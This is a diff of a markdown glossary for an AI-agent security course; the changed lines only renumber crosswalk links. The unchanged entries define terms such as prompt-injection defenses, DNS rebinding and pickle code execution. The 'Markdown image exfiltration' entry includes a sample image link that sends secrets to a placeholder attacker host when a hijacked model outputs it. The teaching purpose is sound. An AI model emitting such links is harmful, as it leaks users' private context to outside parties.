@@ -45,7 +45,7 @@ Every section of this glossary bridges classic security vocabulary directly to m
 - **Audience (`aud` claim):** OAuth/JWT field binding a token strictly to the intended recipient server (`RFC 8707`) ([F09](../01-security-fundamentals/F09-oauth-oidc.md)).
 - **Authentication (`AuthN`) vs. Authorization (`AuthZ`):** AuthN verifies identity; AuthZ decides whether a specific action on a specific target is permitted ([F07](../01-security-fundamentals/F07-authentication.md), [F08](../01-security-fundamentals/F08-authorization-models.md)).
 - **Blast radius:** Maximum damage achievable once a single component, token, or turn is compromised ([F01](../01-security-fundamentals/F01-security-vocabulary.md)).
-- **CaMeL:** *Defeating Prompt Injections by Design* — capability-based architecture isolating a privileged code planner, a tool-less quarantined reader, and capability-tagged data ([005](../00-start-here/005-rosetta-stone-crosswalk.md)).
+- **CaMeL:** *Defeating Prompt Injections by Design* — capability-based architecture isolating a privileged code planner, a tool-less quarantined reader, and capability-tagged data ([004](../00-start-here/004-rosetta-stone-crosswalk.md)).
 - **CIA triad:** Confidentiality (only authorized readers), Integrity (untampered data/actions), Availability (usable under abuse) ([F03](../01-security-fundamentals/F03-cia-aaa.md)).
 - **CISA KEV:** Catalog of Known Exploited Vulnerabilities actively abused in the wild ([F02](../01-security-fundamentals/F02-vulnerability-ecosystem.md)).
 - **CNA (CVE Numbering Authority):** Vendor or organization authorized to assign CVE IDs and publish initial scores ([F02](../01-security-fundamentals/F02-vulnerability-ecosystem.md)).
@@ -60,7 +60,7 @@ Every section of this glossary bridges classic security vocabulary directly to m
 
 - **Data-Flow Diagram (DFD):** Diagram showing external entities, processes, data stores, flows, and red dashed **trust boundaries** ([F04](../01-security-fundamentals/F04-trust-boundaries-dfd.md), [P11](../02-how-ai-and-agents-work/P11-trust-boundaries-in-ai-systems.md)).
 - **Defense in depth:** Layering independent controls across prompt, policy gate, identity, sandbox, egress, and monitoring so single bypasses don't cause breaches ([F06](../01-security-fundamentals/F06-secure-design-principles.md)).
-- **Denial of wallet:** Abuse triggering runaway token/API/tool loops to exhaust compute budgets (`LLM10:2025`, [005](../00-start-here/005-rosetta-stone-crosswalk.md)).
+- **Denial of wallet:** Abuse triggering runaway token/API/tool loops to exhaust compute budgets (`LLM10:2025`, [004](../00-start-here/004-rosetta-stone-crosswalk.md)).
 - **Deterministic vs. probabilistic:** Deterministic code enforces fixed rules (`0%` bypass without bugs); probabilistic models/classifiers always leave an adaptive bypass tail ([T02](../03-why-ai-breaks-security/T02-model-is-not-a-boundary.md)).
 - **DNS rebinding:** Attack where a malicious webpage flips DNS from an external IP to `127.0.0.1` to bypass browser same-origin protections and hit unauthenticated local services ([B13](../06-breach-anatomies/B13-localhost-is-not-a-boundary.md)).
 - **DPoP (`RFC 9449`):** Demonstrating Proof of Possession — sender-constraining OAuth tokens to a client key pair ([F09](../01-security-fundamentals/F09-oauth-oidc.md)).
@@ -69,7 +69,7 @@ Every section of this glossary bridges classic security vocabulary directly to m
 - **Egress control:** Filtering or blocking outbound network requests, emails, DNS lookups, and rendered Markdown URLs ([B01](../06-breach-anatomies/B01-echoleak.md)).
 - **Elicitation (MCP):** Protocol feature allowing an MCP server to request structured user input or notifications via the host UI ([P07](../02-how-ai-and-agents-work/P07-model-context-protocol.md)).
 - **EPSS:** Probability estimate (`0–100%`) that a CVE will be exploited within 30 days ([F02](../01-security-fundamentals/F02-vulnerability-ecosystem.md)).
-- **Excessive agency (`LLM06:2025`):** Granting an LLM too many tools, too much privilege, or unsupervised autonomy ([005](../00-start-here/005-rosetta-stone-crosswalk.md)).
+- **Excessive agency (`LLM06:2025`):** Granting an LLM too many tools, too much privilege, or unsupervised autonomy ([004](../00-start-here/004-rosetta-stone-crosswalk.md)).
 - **Exploit vs. payload:** Exploit = procedure exercising a flaw; payload = instructions or code delivered by that exploit ([F01](../01-security-fundamentals/F01-security-vocabulary.md)).
 - **Fail-safe defaults:** Denying access by default unless explicitly authorized ([F06](../01-security-fundamentals/F06-secure-design-principles.md)).
 - **GHSA (GitHub Security Advisory):** Repository or package advisory ID (`GHSA-xxxx-xxxx-xxxx`) ([F02](../01-security-fundamentals/F02-vulnerability-ecosystem.md)).
@@ -87,12 +87,12 @@ Every section of this glossary bridges classic security vocabulary directly to m
 - **Lethal trifecta:** Simultaneous presence in one session of private data + untrusted content + external communication ([T04](../03-why-ai-breaks-security/T04-lethal-trifecta-rule-of-two.md)).
 - **Markdown image exfiltration:** Hijacked model emits `![alt](https://attacker/?secret=...)` causing the victim's client to auto-fetch and leak sensitive context ([B01](../06-breach-anatomies/B01-echoleak.md), [L03](../labs/L03-markdown-image-exfil/README.md)).
 - **MCP (Model Context Protocol):** Open JSON-RPC protocol linking AI hosts to external tool, resource, and prompt servers ([P07](../02-how-ai-and-agents-work/P07-model-context-protocol.md)).
-- **MITRE ATLAS:** Adversarial Threat Landscape for Artificial-Intelligence Systems matrix (`AML.Txxxx`) ([F05](../01-security-fundamentals/F05-threat-modeling.md), [005](../00-start-here/005-rosetta-stone-crosswalk.md)).
-- **NIST AI 100-2 E2025:** Standard taxonomy of adversarial machine learning attacks and mitigations for predictive and generative AI ([005](../00-start-here/005-rosetta-stone-crosswalk.md)).
+- **MITRE ATLAS:** Adversarial Threat Landscape for Artificial-Intelligence Systems matrix (`AML.Txxxx`) ([F05](../01-security-fundamentals/F05-threat-modeling.md), [004](../00-start-here/004-rosetta-stone-crosswalk.md)).
+- **NIST AI 100-2 E2025:** Standard taxonomy of adversarial machine learning attacks and mitigations for predictive and generative AI ([004](../00-start-here/004-rosetta-stone-crosswalk.md)).
 - **Non-repudiation:** Assurance that an actor cannot credibly deny originating a transaction or statement ([F03](../01-security-fundamentals/F03-cia-aaa.md)).
 - **OAuth 2.x / OIDC:** Delegated API authorization (OAuth) and identity authentication layer (OIDC); OAuth 2.1 remains an IETF Internet-Draft ([F09](../01-security-fundamentals/F09-oauth-oidc.md)).
 - **Open design:** Security must rely on sound architecture and keys, never on hiding prompts or algorithms ([F06](../01-security-fundamentals/F06-secure-design-principles.md)).
-- **OWASP LLM / Agentic / MCP Top 10:** Community risk rankings (`LLM01`–`LLM10`, `ASI01`–`ASI10`, `MCP01`–`MCP10`) ([005](../00-start-here/005-rosetta-stone-crosswalk.md)).
+- **OWASP LLM / Agentic / MCP Top 10:** Community risk rankings (`LLM01`–`LLM10`, `ASI01`–`ASI10`, `MCP01`–`MCP10`) ([004](../00-start-here/004-rosetta-stone-crosswalk.md)).
 - **Passkey / WebAuthn:** Origin-bound asymmetric public-key authentication resistant to phishing ([F07](../01-security-fundamentals/F07-authentication.md)).
 - **PEP / PDP:** Policy Enforcement Point (inline gate blocking calls) + Policy Decision Point (deterministic rule engine like OPA or Cedar) ([F08](../01-security-fundamentals/F08-authorization-models.md)).
 - **Pickle deserialization (`CWE-502`):** Python serialization format that executes arbitrary code (`__reduce__`) upon loading untrusted model files ([F12](../01-security-fundamentals/F12-injection-family-tree.md), [incident-atlas](../06-breach-anatomies/incident-atlas.md)).
@@ -153,7 +153,7 @@ Security should hold even when the attacker knows the rules; prompts sit inside 
 
 ## Further reading
 
-- [005 · The Rosetta Stone (crosswalk)](../00-start-here/005-rosetta-stone-crosswalk.md)
+- [004 · The Rosetta Stone (crosswalk)](../00-start-here/004-rosetta-stone-crosswalk.md)
 - [F01 · Security vocabulary](../01-security-fundamentals/F01-security-vocabulary.md)
 - [Incident Atlas](../06-breach-anatomies/incident-atlas.md)
 
